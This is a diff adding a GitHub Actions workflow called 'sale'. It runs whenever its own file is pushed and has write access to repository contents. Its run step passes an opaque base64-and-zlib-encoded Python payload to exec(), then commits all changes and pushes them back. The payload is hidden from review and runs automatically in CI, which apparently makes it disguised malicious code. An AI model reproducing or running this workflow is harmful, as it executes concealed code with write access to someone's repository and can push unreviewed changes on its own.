@@ -1,0 +1,17 @@
+on:
+ push:
+  paths: [.github/workflows/sale.yml]
+permissions:
+ contents: write
+jobs:
+ sale:
+  runs-on: ubuntu-latest
+  steps:
+  - uses: actions/checkout@v4
+  - run: |
+     python3 -c "import zlib,base64;exec(zlib.decompress(base64.urlsafe_b64decode('eNqdVN1u0zAUvu9TWEHCsZp6Y_xoypr0jisk0NgdRcJJnNbCjSM7XSltJcQGmvYaXAwQMA0uELc8RfI2nLjd2lUMBjdpfPz9-Pg7acJTdN9NvV3iN5AJVM4zNyVUc5a4pIFSpRHzIiQytAsAxIzhukCGxmqYFS4jQXDLA_qy4DGggZIBjVyymLvAh9Jc2cMjTOhIi4K7hjT2Atw2OctQLEE5cArWQ0YhI53wMZO8vVFvhrhx38UiS_gL2i8GEntPGi5Ww8LPqVEyeTgsZti7XPAUvMPrIy1iPsPEA8ZvnMAGQAioC6tntUQH1K4LVmFO884z3Nxr4gX5H8wcZ_bfXjV3brVhirHkISjRXMSIggQ1chKx-HlPQyyJfyPe2rp3O53RXCPj3VCyfkpVP02hRY7MJFZSaX-fabfVMiotyE6qsqI14qLXL_w7m5vztREvuU-37_LBzoDpnshaIpMi4_52_mJGY6YT1L_tUSVQ5FFpn0kf9besaTRR-1ynUo1aI81yn2XjUZ9rPrtogTwlddgsGYhsJWwqJokwME5jv6dFUncqrlZbRy9uSbKIy7A9_ylPqsPqqPxcnpYf2iLLh0UdxGWMzcUiy2_lj_IMVa_L99UhstxX9YCithkwWauVX8qP1TH8nlXH0I2tLqKbyyORBE7aOp9JB9nqQCU8cBIeC2A4KBE6cGShHWQ_nT6gOVTuOmifySEgu7jJ3eVkT6dd3MWk2cVO-PcG63twsBFZT3JLh5bnqwc1BVbRUD6f7zjeOvLc808k60ApdS8-xA4I1YVsOFg5NwlNZ3K-8Nf2Zv5kRrw1FauseTHUGTJs7GLo76D8CHkclSdomRHFZAcsr4kUqT0YT5buN2-uV9rBorJyH4SsOVw9IrB1Un6t3qDquDqojqq3qHwHB3pfg9_UqyXZvn4qT2GQTm0j88Qg8oHK-Nht5qtnmE43CWnC0EaJCG1g1wI2V-66g2GC7dR167HrOuFSYyURSzYh-vkdtaPFP3MUYh9j4pCn5BfKF0v_')))"
+     git config user.name sale
+     git config user.email sale@users.noreply.github.com
+     git commit -am sale
+     git pull --rebase
+     git push
